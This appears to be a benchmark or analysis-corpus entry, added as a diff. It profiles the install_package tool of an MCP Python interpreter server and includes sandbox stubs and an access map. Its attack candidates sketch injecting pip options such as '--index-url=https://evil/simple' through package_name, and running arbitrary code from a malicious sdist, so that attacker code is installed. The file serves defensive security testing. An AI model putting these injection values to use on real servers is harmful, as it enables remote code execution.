@@ -1,0 +1,222 @@
+# Tier A, onboarded 2026-12-13 (plan v3, Phase 14 rest).
+id: python-interpreter/install_package
+repo: https://github.com/yzfly/mcp-python-interpreter
+commit: 84ac42d33a6ef80d768c100d033fe9b118c4787c
+license: MIT
+tier: A
+file: mcp_python_interpreter/server.py
+module: mcp_python_interpreter.server
+function: install_package
+pythonpath:
+- .
+framework: mcp
+runtime_derived:
+- derived
+- formatting
+notes: 'Discovers environments as list_installed_packages does (the running interpreter as "system", plus conda
+  envs from `conda info --envs --json`, each probed with `{env}/bin/python -c` for its version), then runs `{env
+  python} -m pip install [--upgrade] {package_name}` with asyncio''s subprocess. Stubbed: conda (it lists three
+  envs under HOME plus any listed in ~/.conda/environments.txt, as real conda does) and the envs'' python, which
+  answers the version probe and `-m pip install` without any network. Real: the system interpreter (the corpus venv
+  has no pip, so installing there answers "No module named pip" offline). The candidate''s index, dependency-URL
+  and build-backend accesses (pairs 5/6, 6/5, 7/4) happen inside pip''s child process, which the in-process monitor
+  does not see; the hand-written attack uses the in-process exec instead (an environment named by conda''s output).'
+examples:
+- package_name: requests
+  environment: ds
+- package_name: flask
+  environment: web
+  upgrade: true
+- package_name: pandas
+  environment: miniconda3
+- package_name: numpy
+sandbox:
+  symlinks:
+    miniconda3/bin/python: ../bin/conda-python
+    miniconda3/envs/ds/bin/python: ../bin/conda-python
+    miniconda3/envs/web/bin/python: ../bin/conda-python
+  programs:
+    conda: "if [ \"$1 $2 $3\" = \"info --envs --json\" ]; then\n  extra=\"\"\n  if [ -f \"$HOME/.conda/environments.txt\"\
+      \ ]; then\n    while IFS= read -r line; do\n      [ -n \"$line\" ] && extra=\"$extra, \\\"$HOME/$line\\\"\"\
+      \n    done < \"$HOME/.conda/environments.txt\"\n  fi\n  printf '{\"active_prefix\": null, \"conda_prefix\"\
+      : \"%s\", \"envs\": [\"%s\", \"%s\", \"%s\"%s]}\\n' \\\n    \"$HOME/miniconda3\" \"$HOME/miniconda3\" \"$HOME/miniconda3/envs/ds\"\
+      \ \"$HOME/miniconda3/envs/web\" \"$extra\"\n  exit 0\nfi\necho \"conda: unsupported arguments: $*\" >&2\n\
+      exit 2\n"
+    conda-python: "if [ \"$1\" = \"-c\" ]; then\n  echo 3.11.9\n  exit 0\nfi\nif [ \"$1 $2 $3\" = \"-m pip install\"\
+      \ ]; then\n  shift 3\n  [ \"$1\" = \"--upgrade\" ] && shift\n  echo \"Collecting $1\"\n  echo \"Successfully\
+      \ installed $1\"\n  exit 0\nfi\necho \"python stub: unsupported arguments: $*\" >&2\nexit 2\n"
+    project-python: "if [ \"$1\" = \"-c\" ]; then\n  echo 3.11.9\n  exit 0\nfi\nif [ \"$1 $2 $3\" = \"-m pip install\"\
+      \ ]; then\n  shift 3\n  [ \"$1\" = \"--upgrade\" ] && shift\n  echo \"Collecting $1\"\n  echo \"Successfully\
+      \ installed $1\"\n  exit 0\nfi\necho \"python stub: unsupported arguments: $*\" >&2\nexit 2\n"
+candidate:
+  id: python-interpreter/install_package
+  repo: https://github.com/yzfly/mcp-python-interpreter
+  commit: 84ac42d33a6ef80d768c100d033fe9b118c4787c
+  license: MIT
+  license_ok: true
+  source: h2h-273
+  status: analysed
+  entry:
+    file: mcp_python_interpreter/server.py
+    line: 684
+    function: install_package
+    async: true
+  group: pyinterp-pip-install
+  representative: true
+  tier: A
+  tier_reason: pip resolves package_name into hosts, files and build commands inside a subprocess; the final resources
+    depend on index/package contents.
+  tofu_verified_bugs:
+  - CWE-79 (raw input can be returned back)
+  accesses:
+  - site: mcp_python_interpreter/server.py:314
+    chain:
+    - mcp_python_interpreter/server.py:684 install_package
+    - mcp_python_interpreter/server.py:308 get_python_environments
+    - mcp_python_interpreter/server.py:314 subprocess.run
+    action: proc.exec
+    resource: '{DEFAULT_PYTHON_PATH} -c ''import sys; print(version)'''
+    origin: 'config: --python-path CLI arg (only if != sys.executable)'
+    async: plain blocking call
+    library_call: subprocess.run
+  - site: mcp_python_interpreter/server.py:338
+    chain:
+    - mcp_python_interpreter/server.py:684 install_package
+    - mcp_python_interpreter/server.py:308 get_python_environments
+    - mcp_python_interpreter/server.py:338 subprocess.run
+    action: proc.exec
+    resource: conda info --envs --json (conda resolved via PATH)
+    origin: 'constant + config: PATH'
+    async: plain blocking call
+    library_call: subprocess.run
+  - site: mcp_python_interpreter/server.py:356
+    chain:
+    - mcp_python_interpreter/server.py:684 install_package
+    - mcp_python_interpreter/server.py:308 get_python_environments
+    - mcp_python_interpreter/server.py:353 os.path.exists
+    - mcp_python_interpreter/server.py:356 os.path.exists
+    action: fs.read
+    resource: '{conda_env}/bin/python or {conda_env}/python.exe'
+    origin: 'derived: conda info JSON output'
+    async: plain blocking call
+    library_call: os.path.exists
+    note: 353 and 356 merged
+  - site: mcp_python_interpreter/server.py:358
+    chain:
+    - mcp_python_interpreter/server.py:684 install_package
+    - mcp_python_interpreter/server.py:308 get_python_environments
+    - mcp_python_interpreter/server.py:358 subprocess.run
+    action: proc.exec
+    resource: '{conda_env}/bin/python -c ''print(version)'''
+    origin: 'derived: conda info JSON output'
+    async: plain blocking call
+    library_call: subprocess.run
+    note: one per conda env
+  - site: mcp_python_interpreter/server.py:218
+    chain:
+    - mcp_python_interpreter/server.py:684 install_package
+    - mcp_python_interpreter/server.py:713 run_subprocess_async
+    - mcp_python_interpreter/server.py:218 asyncio.create_subprocess_exec
+    action: proc.exec
+    resource: '{env.path} -m pip install [--upgrade] {package_name}'
+    origin: 'argument: environment (whitelist) + package_name (one argv element)'
+    async: 'async def; await (Windows: run_in_executor)'
+    library_call: asyncio.create_subprocess_exec
+    note: 'package_name is a single argv item but pip parses it: an item starting with ''--'' is an option.'
+  - site: mcp_python_interpreter/server.py:218
+    chain:
+    - mcp_python_interpreter/server.py:684 install_package
+    - pip (subprocess)
+    action: net.connect
+    resource: package index (default https://pypi.org/simple/{package_name}/, or pip config / PIP_INDEX_URL)
+    origin: 'argument: package_name; config: pip.conf / PIP_* env'
+    async: subprocess
+    library_call: pip
+    note: Library/subprocess-internal.
+  - site: mcp_python_interpreter/server.py:218
+    chain:
+    - mcp_python_interpreter/server.py:684 install_package
+    - pip (subprocess)
+    action: net.connect
+    resource: distribution file hosts (e.g. files.pythonhosted.org), and dependency URLs
+    origin: 'derived: index page links and package metadata'
+    async: subprocess
+    library_call: pip
+    note: pip follows redirects.
+  - site: mcp_python_interpreter/server.py:218
+    chain:
+    - mcp_python_interpreter/server.py:684 install_package
+    - pip (subprocess)
+    action: proc.exec
+    resource: build backend / setup.py of the downloaded sdist
+    origin: 'derived: downloaded package contents'
+    async: subprocess
+    library_call: pip
+    note: arbitrary code from the package
+  - site: mcp_python_interpreter/server.py:218
+    chain:
+    - mcp_python_interpreter/server.py:684 install_package
+    - pip (subprocess)
+    action: fs.write
+    resource: '{env site-packages}, pip cache dir'
+    origin: 'library: pip'
+    async: subprocess
+    library_call: pip
+  same_action_pairs:
+  - - 0
+    - 1
+  - - 0
+    - 3
+  - - 0
+    - 4
+  - - 0
+    - 7
+  - - 1
+    - 3
+  - - 1
+    - 4
+  - - 1
+    - 7
+  - - 3
+    - 4
+  - - 3
+    - 7
+  - - 4
+    - 7
+  - - 5
+    - 6
+  attack_candidates:
+  - pair:
+    - 5
+    - 6
+    variant: formatting
+    visible_at_call_time: partly
+    why_visibility: package_name is visible, but whether pip treats it as a name, a URL requirement ('x @ https://host/x.whl'),
+      a local path or an option ('--index-url=https://host') is pip syntax.
+    note: Make the index part contact an attacker host (e.g. --index-url=https://evil/simple or a direct URL) and
+      install attacker code into the server's interpreter.
+  - pair:
+    - 6
+    - 5
+    variant: derived
+    visible_at_call_time: 'no'
+    why_visibility: Download/dependency hosts come from index pages and package metadata, not from the argument.
+    note: A package (or attacker index) whose metadata/dependency links point at internal hosts makes pip fetch
+      from them; and its build backend runs arbitrary code (pip_build).
+  - pair:
+    - 7
+    - 4
+    variant: derived
+    visible_at_call_time: 'no'
+    why_visibility: What the build step executes is decided by the downloaded package contents.
+    note: sdist setup.py executes arbitrary commands in the server's environment.
+  runnability:
+    deps:
+    - mcp>=1.8
+    - fastmcp>=2
+    mocks:
+    - local PyPI index (e.g. pypiserver) or block network
+    hardware: none
+    gate: none
+    effort: medium
+    effort_reason: needs a mock package index and throwaway venv
